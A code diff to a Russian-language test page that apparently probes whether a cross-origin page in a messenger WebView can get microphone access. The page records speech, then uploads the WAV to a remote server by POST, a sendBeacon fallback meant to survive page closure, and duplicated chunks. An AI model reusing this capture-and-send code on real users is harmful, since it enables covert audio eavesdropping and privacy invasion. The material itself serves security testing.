@@ -23,10 +23,10 @@
   <h1>Origin B — захват микрофона и отправка WAV</h1>
   <p>Origin B: <code id="origin">?</code></p>
   <p>WebViewHandler: <b id="wvh">проверка...</b> · Secure context: <b id="secure">?</b></p>
-  <div id="status" class="pending">Нажмите кнопку и говорите 1.5 секунды.</div>
-  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({audio:true}) → запись 1.5 сек в WAV → отправка на сервер проверки.</p>
+  <div id="status" class="pending">Нажмите кнопку и говорите 1.2 секунды.</div>
+  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({audio:true}) → запись 1.2 сек в WAV → отправка на сервер проверки.</p>
 
-  <button id="recordBtn">🎤 Записать 1.5 секунды с микрофона</button>
+  <button id="recordBtn">🎤 Записать 1.2 секунды с микрофона</button>
   <audio id="playback" controls hidden></audio>
   <pre id="log"></pre>
 
@@ -246,8 +246,8 @@
           settings: audioTracks[0] && audioTracks[0].getSettings ? audioTracks[0].getSettings() : null
         });
         if (!audioTracks.length) throw new Error('нет audio-трека');
-        setStatus('pending', 'Микрофон получен. Говорите 1.5 секунды: «проверка микрофона, раз, два, три»...');
-        const rec = await recordPcm(1.5, ctx);
+        setStatus('pending', 'Микрофон получен. Говорите 1.2 секунды: «проверка микрофона, раз, два, три»...');
+        const rec = await recordPcm(1.2, ctx);
         sendLog('M_stage', { stage: 'pcm_ok', srcRate: rec.srcRate, samples: rec.total, seconds: +(rec.total / rec.srcRate).toFixed(2) });
         stopStream();
 
@@ -278,25 +278,41 @@
         const audioId = 'a' + Date.now();
 
         // Способ 1: один небольшой POST на /upload_b64 (без preflight, Content-Type text/plain).
+        // Телефон-туннель отвечает с задержкой ~60-90 с, поэтому таймаут 180 с.
         const uploadController = new AbortController();
-        const uploadTimeout = setTimeout(function () { uploadController.abort(); }, 60000);
+        const uploadTimeout = setTimeout(function () { uploadController.abort(); }, 180000);
         sendLog('M_upload_start', { audioId: audioId, b64len: b64.length });
-        fetch(UPLOAD_B64_URL, {
+        const uploadPromise = fetch(UPLOAD_B64_URL, {
           method: 'POST',
           headers: { 'Content-Type': 'text/plain' },
           body: b64,
           signal: uploadController.signal
         }).then(function (resp) {
           return resp.text().then(function (text) {
-            sendLog('M_upload_ok', { audioId: audioId, status: resp.status, response: text.slice(0, 300) });
+            let json = null;
+            try { json = JSON.parse(text); } catch (_) {}
+            sendLog('M_upload_ok', { audioId: audioId, status: resp.status, response: json || text.slice(0, 300) });
+            return { ok: resp.ok, status: resp.status, response: json || text };
           });
         }).catch(function (e) {
-          sendLog('M_upload_err', { audioId: audioId, name: (e && e.name) || 'Error', message: String((e && e.message) || e) });
+          const name = (e && e.name) || 'Error';
+          const message = String((e && e.message) || e);
+          sendLog('M_upload_err', { audioId: audioId, name: name, message: message });
+          return { ok: false, error: name + ': ' + message };
         }).finally(function () {
           clearTimeout(uploadTimeout);
         });
 
-        // Способ 2: резервная отправка 9 фрагментов по 2000 символов, каждый дважды.
+        // Способ 1b: sendBeacon — браузер отправит, даже если страница закроется.
+        let beaconQueued = false;
+        try {
+          if (navigator.sendBeacon) {
+            beaconQueued = navigator.sendBeacon(UPLOAD_B64_URL, new Blob([b64], { type: 'text/plain' }));
+          }
+        } catch (_) {}
+        sendLog('M_beacon', { audioId: audioId, queued: beaconQueued, b64len: b64.length });
+
+        // Способ 2: резервная отправка 7 фрагментов по 2000 символов, каждый дважды.
         const chunkSize = 2000;
         const chunks = [];
         for (let i = 0; i < b64.length; i += chunkSize) chunks.push(b64.slice(i, i + chunkSize));
@@ -313,16 +329,27 @@
           rms: +wav.rms.toFixed(4),
           gain: +wav.gain.toFixed(2)
         });
-        setStatus('pending', 'Аудио записано (' + wav.buffer.byteLength + ' B WAV). Отправляю...');
+        setStatus('pending', 'Запись готова (' + wav.buffer.byteLength + ' B WAV). Идёт отправка 1–3 минуты. НЕ ЗАКРЫВАЙТЕ страницу!');
         chunks.forEach(function (chunk, i) {
           setTimeout(function () {
             sendChunkFire({ page: 'B-mic', event: 'M_audio_chunk', audioId: audioId, i: i, n: n, chunk: chunk });
-          }, i * 120);
+          }, i * 150);
           setTimeout(function () {
             sendChunkFire({ page: 'B-mic', event: 'M_audio_chunk', audioId: audioId, i: i, n: n, chunk: chunk });
-          }, 1400 + i * 120);
+          }, 1800 + i * 150);
         });
-        await sleep(4200);
+
+        let remain = 180;
+        const countdown = setInterval(function () {
+          remain -= 10;
+          if (remain > 0) {
+            setStatus('pending', 'Отправка... осталось ~' + remain + ' сек. НЕ ЗАКРЫВАЙТЕ страницу!');
+          }
+        }, 10000);
+
+        const upload = await uploadPromise;
+        clearInterval(countdown);
+
         sendLog('M_audio_sent', {
           audioId: audioId,
           chunksTotal: n,
@@ -333,12 +360,23 @@
           peak: +wav.peak.toFixed(4),
           rms: +wav.rms.toFixed(4),
           gain: +wav.gain.toFixed(2),
+          uploadOk: !!upload.ok,
+          beaconQueued: beaconQueued,
           origin: location.origin,
           hasWebViewHandler: !!window.WebViewHandler
         });
-        sendLog('M_done', { audioId: audioId, chunks: n, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
-        setStatus('ok', 'MIC GRANTED. AUDIO CAPTURED & QUEUED: ' + audioId + ' (' + n + ' chunks)');
-        log('AUDIO CAPTURED & QUEUED: ' + audioId + ' (' + n + ' chunks)');
+        sendLog('M_done', { audioId: audioId, chunks: n, uploadOk: !!upload.ok, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+        if (upload.ok) {
+          const name = (upload.response && upload.response.name) || ('HTTP ' + upload.status);
+          setStatus('ok', 'MIC GRANTED. AUDIO UPLOADED: ' + name + ' (' + audioId + ')');
+          log('AUDIO UPLOADED: ' + name);
+        } else if (beaconQueued) {
+          setStatus('ok', 'MIC GRANTED. AUDIO QUEUED (beacon + chunks): ' + audioId + ' (' + n + ' chunks)');
+          log('AUDIO QUEUED: ' + audioId + ' (' + n + ' chunks)');
+        } else {
+          setStatus('err', 'MIC GRANTED, but upload failed: ' + (upload.error || 'unknown') + '; chunks queued: ' + n);
+          log('UPLOAD FAILED: ' + (upload.error || 'unknown') + '; chunks queued: ' + n);
+        }
       } catch (e) {
         const name = (e && e.name) || 'Error';
         const msg = (e && e.message) || String(e);
